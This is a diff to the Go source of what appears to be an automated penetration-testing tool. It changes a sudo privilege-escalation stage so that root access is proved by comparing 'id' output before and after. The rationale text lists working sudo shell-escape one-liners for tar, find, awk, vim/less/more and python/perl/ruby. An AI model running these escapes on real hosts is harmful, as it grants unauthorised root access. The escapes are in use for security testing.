@@ -350,15 +350,22 @@ func addEnumAndEscalate(add func(*Stage), host, session string) {
 		Requires: []Requirement{{Kind: KindSessionAs, Target: host}},
 		Action: StageAction{Tool: "shellsession", Target: host,
 			Params: map[string]string{"op": "run", "session": session,
-				"command": "sudo -n ${sudo_command}"},
+				// A baseline id, the escalation, then a readback id. The readback is
+				// not decoration: the proof is read off the TRANSITION between the two
+				// id lines (issue #37), never off a single uid=0 anywhere in the output.
+				// The escape's own stdout printing uid=0(root) proves nothing, because a
+				// readback that still shows the entry identity is what a refused
+				// escalation leaves last — so the trailing id is the thing that decides.
+				"command": "id; sudo -n ${sudo_command}; id"},
 			Rationale: "the exact command the sudoers entry allows, carried out of the " +
-				"enumeration rather than guessed. IF THAT BINARY HAS A KNOWN SHELL ESCAPE, " +
-				"this command is the thing to edit before running: tar takes " +
-				"--checkpoint=1 --checkpoint-action=exec=/bin/sh, find takes -exec /bin/sh ;, " +
-				"awk takes BEGIN{system(\"/bin/sh\")}, vim/less/more take :!/bin/sh, and " +
-				"python/perl/ruby take their -c. Running the binary bare proves nothing and " +
-				"harms nothing, and the proof pattern demands uid=0 so a wrong guess grants " +
-				"no capability. Choosing the escape for the binary in front of you is " +
+				"enumeration rather than guessed, wrapped in a baseline id and a readback id. " +
+				"IF THAT BINARY HAS A KNOWN SHELL ESCAPE, the middle command is the thing to " +
+				"edit before running: tar takes --checkpoint=1 --checkpoint-action=exec=/bin/sh, " +
+				"find takes -exec /bin/sh ;, awk takes BEGIN{system(\"/bin/sh\")}, vim/less/more " +
+				"take :!/bin/sh, and python/perl/ruby take their -c. Running the binary bare " +
+				"proves nothing and harms nothing. The rung is granted only if the readback id " +
+				"reads root where the baseline did not — the escape's own uid=0 output is not " +
+				"accepted as proof. Choosing the escape for the binary in front of you is " +
 				"operator judgement, and this proposal does not pretend otherwise"},
 		Proof: `uid=0\(root\)|^root$`,
 		Gains: []Capability{{Kind: KindPrivilegedExec, Subject: "root", Target: host,
